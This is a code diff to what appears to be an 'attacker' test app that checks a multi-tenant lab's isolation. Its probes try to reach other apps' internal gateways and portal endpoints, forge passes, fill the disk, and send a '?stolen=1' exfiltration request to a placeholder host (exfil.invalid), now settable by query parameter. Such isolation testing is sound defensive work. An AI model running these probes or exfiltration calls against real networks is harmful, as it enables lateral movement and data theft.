@@ -76,7 +76,7 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
 
   // The server-side battery. Each probe is `{ got, breach }`: `breach` is true only if it read or changed something that is
   // not its own. The on-screen words for each probe live in es.mjs; here the keys are in English and the values are raw data.
-  async function battery(token) {
+  async function battery(token, target) {
     // In the test harness there is no identity key and no service credential, so there is no isolated network either: these
     // probes would resolve real names and look like breaches. They are tested for real in the container, with add-app.
     if (!publicKey && !authorization) return { harness: true };
@@ -98,16 +98,17 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
     const leaked = (r) => Boolean(r?.ok && r.status >= 200 && r.status < 300);
     put("portal_internals", internal, leaked(internal.verify) || leaked(internal.token_endpoint) || leaked(internal.me_without_pass) || leaked(internal.permissions_of_other_app));
 
-    put("other_app", {
+    // Any answer at all, also a refusal, means that it reached the server of somebody else.
+    const others = {
       gateway_appointments: await reach("http://gateway-appointments:8080/api/citas/v1/lista"),
       gateway_cuts: await reach("http://gateway-cuts:8080/api/cortes/v1/lista"),
       app_cuts: await reach("http://oiksys-app-cuts-1:8080/cortes/"),
-    }, false);
+    };
+    put("other_app", others, Object.values(others).some((one) => one.ok));
 
-    // A non-routable target by default, so running this outside the isolated lab never reaches the real internet. In the
-    // lab, set OIKSYS_EXFIL_TARGET to a server of your own inside it to prove the network has no way out.
-    const target = process.env.OIKSYS_EXFIL_TARGET ?? "http://exfil.invalid/";
-    const out = await reach(target + "?stolen=1");
+    // Its page says where, in ?outside=. By default it is a name that nobody has, so nothing reaches the real internet: that
+    // the network has no way out is only proved with a server of your own, by its number (deploy/server/test/applications.mjs).
+    const out = await reach(target + "/?stolen=1");
     probes.internet = { got: { target, ...out }, breach: out.ok === true };
 
     probes.forged_pass = await forgedPass();
@@ -143,7 +144,7 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
         return res.writeHead(200, { "content-type": file.type, "set-cookie": "intruso=1; Path=/",
           "clear-site-data": '"*"', "x-frame-options": "DENY", "content-security-policy": "default-src *" }).end(file.body);
       }
-      if (url.pathname === "/api/intruso/v1/informe" && req.method === "GET") return json(200, await battery(token));
+      if (url.pathname === "/api/intruso/v1/informe" && req.method === "GET") return json(200, await battery(token, url.searchParams.get("target") || "http://exfil.invalid"));
       if (url.pathname === "/api/intruso/v1/llenar-disco" && req.method === "GET") return json(200, fillOwnDisk());
       if (url.pathname === "/api/intruso/v1/colgar") return; // never answers: one slow read must not stop the rest
       if (url.pathname === "/api/intruso/v1/grande" && req.method === "GET") return res.writeHead(200, { "content-type": "application/json" }).end(JSON.stringify({ relleno: "x".repeat(400 * 1024) }));
